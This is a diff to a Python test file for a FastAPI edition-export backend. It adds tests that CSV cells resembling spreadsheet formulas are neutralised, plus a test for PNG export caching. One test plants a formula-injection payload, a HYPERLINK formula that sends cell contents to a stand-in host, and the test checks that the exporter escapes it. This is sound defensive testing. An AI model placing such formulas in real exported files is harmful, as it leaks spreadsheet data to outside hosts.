@@ -9,7 +9,7 @@ import pytest
 from fastapi.testclient import TestClient
 from PIL import Image
 
-from backend.app import glyph_index, tablet_demo
+from backend.app import edition_export, glyph_index, tablet_demo
 from backend.app.main import app
 from backend.tests.test_corpus_tablets import corpus_index, fake, tracing  # noqa: F401  (fixtures)
 from backend.tests.test_editions import an_edition, editions, person, release  # noqa: F401
@@ -155,3 +155,54 @@ def test_exports_follow_the_release_visibility(released, fake):
     assert get(f"/editions/{released['id']}/export.json").status_code == 404
     assert get("/editions/999/export.csv").status_code == 404
     assert get(f"/editions/{released['id']}/export.docx").status_code in (404, 422)
+
+
+def test_csv_cells_that_look_like_formulas_are_neutralised(released, monkeypatch):
+    original = edition_export._boxes
+
+    def hostile(release):
+        rows = original(release)
+        rows[0]["source_author"] = '=HYPERLINK("http://example.invalid/?"&A1,"click")'
+        rows[0]["sign"] = "@SUM(1+1)"
+        return rows
+
+    monkeypatch.setattr(edition_export, "_boxes", hostile)
+    with TestClient(app) as client:
+        text = client.get(f"/editions/{released['id']}/export.csv").content.decode("utf-8-sig")
+    (row,) = list(csv.DictReader(io.StringIO(text.split("\n", 1)[1])))
+    assert row["source_author"].startswith("'=HYPERLINK")
+    assert row["sign"] == "'@SUM(1+1)"
+    assert row["x"] == "100"  # numbers stay numbers
+
+
+@pytest.mark.parametrize(
+    "value, safe",
+    [
+        ("=1+1", "'=1+1"),
+        ("+1", "'+1"),
+        ("-1", "'-1"),
+        ("@a", "'@a"),
+        ("\tx", "'\tx"),
+        ("\rx", "'\rx"),
+        ("ka", "ka"),
+        (-1, -1),
+        (None, None),
+        ("", ""),
+    ],
+)
+def test_spreadsheet_safe(value, safe):
+    assert edition_export.spreadsheet_safe(value) == safe
+
+
+def test_image_exports_are_rendered_once_per_release(released, monkeypatch):
+    edition_export.clear_rendered()
+    calls = []
+    real = edition_export.to_png
+    monkeypatch.setattr(
+        edition_export, "to_png", lambda release, path: calls.append(1) or real(release, path)
+    )
+    with TestClient(app) as client:
+        first = client.get(f"/editions/{released['id']}/export.png").content
+        second = client.get(f"/editions/{released['id']}/export.png").content
+    assert first == second and len(calls) == 1
+    edition_export.clear_rendered()
